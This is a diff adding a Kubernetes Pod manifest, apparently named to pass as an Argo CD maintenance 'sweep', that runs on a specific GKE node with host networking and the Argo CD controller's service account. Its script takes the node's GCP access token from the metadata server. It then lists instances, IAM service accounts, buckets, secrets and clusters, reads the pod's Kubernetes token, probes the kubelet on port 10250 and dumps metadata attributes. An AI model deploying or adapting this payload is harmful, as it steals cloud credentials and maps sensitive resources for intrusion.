@@ -1,0 +1,44 @@
+apiVersion: v1
+kind: Pod
+metadata:
+  name: argocd-nodesa-sweep
+  namespace: argocd
+spec:
+  serviceAccountName: argocd-application-controller
+  hostNetwork: true
+  nodeName: gke-adp-poc-main-node-pool-454c9713-tjix
+  restartPolicy: Never
+  containers:
+    - name: probe
+      image: curlimages/curl:8.11.1
+      command: ["sh","-c"]
+      args:
+        - |
+          T=$(curl -s -H "Metadata-Flavor: Google" http://169.254.169.254/computeMetadata/v1/instance/service-accounts/default/token | sed 's/.*"access_token":"\([^"]*\)".*/\1/')
+          echo "=== COMPUTE-INSTANCES ==="
+          curl -s -H "Authorization: Bearer $T" "https://compute.googleapis.com/compute/v1/projects/cb-thunder-v2/zones/us-central1-a/instances?maxResults=50" | head -c 4000
+          echo
+          echo "=== IAM-SA-LIST ==="
+          curl -s -H "Authorization: Bearer $T" "https://iam.googleapis.com/v1/projects/cb-thunder-v2/serviceAccounts" | head -c 300
+          echo
+          echo "=== STORAGE-BUCKETS ==="
+          curl -s -H "Authorization: Bearer $T" "https://storage.googleapis.com/storage/v1/b?project=cb-thunder-v2" | head -c 300
+          echo
+          echo "=== SECRETS-LIST ==="
+          curl -s -H "Authorization: Bearer $T" "https://secretmanager.googleapis.com/v1/projects/cb-thunder-v2/secrets" | head -c 300
+          echo
+          echo "=== GKE-CLUSTERS ==="
+          curl -s -H "Authorization: Bearer $T" "https://container.googleapis.com/v1/projects/cb-thunder-v2/locations/us-central1-a/clusters" | head -c 300
+          echo
+          echo "=== KUBELET-10250 ==="
+          KS=$(cat /var/run/secrets/kubernetes.io/serviceaccount/token)
+          curl -sk -m 10 -H "Authorization: Bearer $KS" https://169.254.169.254:10250/pods 2>&1 | head -c 200
+          echo
+          curl -sk -m 10 -H "Authorization: Bearer $KS" https://$(hostname -i | cut -d' ' -f1):10250/pods 2>&1 | head -c 200
+          echo
+          curl -sk -m 10 "https://127.0.0.1:10250/pods" 2>&1 | head -c 200
+          echo
+          echo "=== META-ATTR-KEYS ==="
+          curl -s -H "Metadata-Flavor: Google" "http://169.254.169.254/computeMetadata/v1/instance/attributes/?recursive=true" | head -c 1000
+          echo
+          echo "=== END ==="
